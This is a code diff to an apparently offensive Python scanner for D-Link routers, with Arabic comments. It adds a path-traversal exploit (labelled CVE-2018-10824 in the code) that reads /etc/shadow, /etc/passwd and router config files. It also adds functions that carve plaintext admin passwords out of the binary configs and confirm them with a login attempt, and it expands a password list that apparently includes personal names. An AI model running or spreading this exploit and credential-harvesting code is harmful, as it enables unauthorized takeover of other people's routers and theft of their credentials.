@@ -36,7 +36,12 @@ def _save_dlink(): _save(DLINK_STORE, DLINK_JOBS)
 # ========== D-LINK ENGINE ==========
 DL_UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/120.0.0.0 Safari/537.36"
 
-COMMON_PASSWORDS = ["", "admin", "password", "123456", "admin123", "root", "toor",
+COMMON_PASSWORDS = ["amittima", "Amit", "amit", "dlinkrouter", "DlinkRouter",
+    "Admin", "admin", "password", "1234", "12345", "123456", "dlink", "dlink123",
+    "dlinkadmin", "Dlink", "DlinkAdmin", "changeme", "passw0rd", "P@ssw0rd",
+    "qwerty", "letmein", "welcome", "root", "toor", "dwr921", "DWR-921",
+    "DWR921", "dwr-921", "admin123", "Admin123", "12345678", "1234567890",
+"", "admin", "password", "123456", "admin123", "root", "toor",
     "dlink", "dlinkadmin", "dlink123", "Admin", "Admin123", "Dlink", "DlinkAdmin",
     "changeme", "passw0rd", "P@ssw0rd", "qwerty", "letmein", "welcome",
     "12345678", "1234567890", "123456789", "dwr-921", "DWR-921", "dwr921"]
@@ -115,6 +120,45 @@ def _try_crack_md5(h):
     for pwd in COMMON_PASSWORDS:
         if hashlib.md5(pwd.encode()).hexdigest() == h.lower(): return pwd
     return ""
+
+
+
+def _strings_from_binary(raw_bytes, min_len=4):
+    """يستخرج السلاسل النصية القابلة للطباعة من ملف ثنائي."""
+    try:
+        if isinstance(raw_bytes, bytes):
+            text = raw_bytes.decode("latin-1", "ignore")
+        else:
+            text = raw_bytes
+        return re.findall(r'[ -~]{' + str(min_len) + r',}', text)
+    except Exception:
+        return []
+
+def _extract_plaintext_password_from_binary(raw_bytes):
+    """يبحث عن AdminPassword/Password/Passwd في النصوص المستخرجة من ملف ثنائي."""
+    strings = _strings_from_binary(raw_bytes)
+    if not strings:
+        return {}
+    joined = "\n".join(strings)
+    # أنماط شائعة في csman: AdminPassword=xxx أو Password=xxx
+    patterns = [
+        r'(?:AdminPassword|AdminPass|sysAdminPassword|HTTPPassword|Password|Passwd|Pwd)[=:]\s*([^\s\r\n;\'"]{2,})',
+        r'([A-Za-z0-9@#$%^&*_.-]{4,})\s*$',  # آخر سلسلة في الملف غالباً كلمة المرور
+    ]
+    for pat in patterns:
+        m = re.search(pat, joined, re.I | re.M)
+        if m:
+            val = m.group(1).strip()
+            if val and not _looks_masked(val) and _is_valid_password(val):
+                return {"password": val, "field": "binary_strings"}
+    # بحث عن "password" كسلسلة مستقلة يتبعها سلسلة أخرى
+    for i, st in enumerate(strings):
+        if st.lower() in ("password", "adminpassword", "passwd") and i + 1 < len(strings):
+            cand = strings[i + 1].strip()
+            if cand and _is_valid_password(cand) and not _looks_masked(cand):
+                return {"password": cand, "field": "binary_strings_adjacent"}
+    return {}
+
 
 def _extract_config_fields(text):
     fields = {}
@@ -277,20 +321,40 @@ def _scan_target(host, port, timeout=8):
     except Exception: pass
 
     # Path traversal — try many files, DO NOT break on first success
-    traversal_paths = ["/etc/passwd","/etc/shadow","/etc/version","/etc/board.json",
-                       "/tmp/csman/0","/tmp/XXX/0","/tmp/config/0","/tmp/var/config/csman/0",
-                       "/var/config/0","/etc/csman/0","/tmp/sysinfo/model","/proc/version"]
+    traversal_paths = ["/tmp/XXX/0","/tmp/csman/0","/tmp/config/0","/var/config/0",
+                       "/etc/passwd","/etc/shadow","/etc/version","/etc/board.json",
+                       "/tmp/var/config/csman/0","/etc/csman/0","/tmp/sysinfo/model","/proc/version"]
     prefixes = ["/uir//","/uir/..//","/uir/../"]
     traversal_ok = False; files_read = 0
     for fpath in traversal_paths:
         for prefix in prefixes:
             try:
                 r = s.get(f"{base}{prefix}{fpath.lstrip('/')}", timeout=timeout)
-                if r.status_code != 200 or not r.text or len(r.text) < 10: continue
-                txt = r.text
-                if re.search(r'<html|<head|<body|<!doctype|<script', txt[:500], re.I): continue
+                if r.status_code != 200 or not r.content or len(r.content) < 10: continue
+                raw = r.content
+                # رفض HTML
+                head = raw[:500].decode("latin-1", "ignore").lower()
+                if re.search(r'<html|<head|<body|<!doctype|<script', head): continue
                 traversal_ok = True; files_read += 1
-                res["leaks"][fpath] = txt[:250]
+                # تخزين أول 250 حرفاً من النص المستخرج
+                strings_preview = _strings_from_binary(raw)[:5]
+                res["leaks"][fpath] = " | ".join(strings_preview)[:250]
+
+                # ✅ معالجة الملفات الثنائية (config) أولاً — كلمة المرور نص صريح
+                if "/tmp/" in fpath or "config" in fpath:
+                    bin_creds = _extract_plaintext_password_from_binary(raw)
+                    if bin_creds.get("password"):
+                        user = res["username"] or "admin"
+                        pwd = bin_creds["password"]
+                        verified = _verify_dl_login(host, port, timeout, user, pwd)
+                        res["username"] = user; res["password"] = pwd
+                        res["source"] = f"CVE-2018-10824 ({fpath} -> {bin_creds.get('field','binary')})" + (" [verified]" if verified else " [UNVERIFIED]")
+                        if verified: res["vulnerable"] = True
+                        else: res["reason"] = "Plaintext password extracted from binary but login failed"
+                        break
+
+                # معالجة الملفات النصية العادية (passwd/shadow/version)
+                txt = raw.decode("latin-1", "ignore")
                 _analyze_leaked(res, fpath, txt, host, port, timeout)
                 break
             except Exception: continue
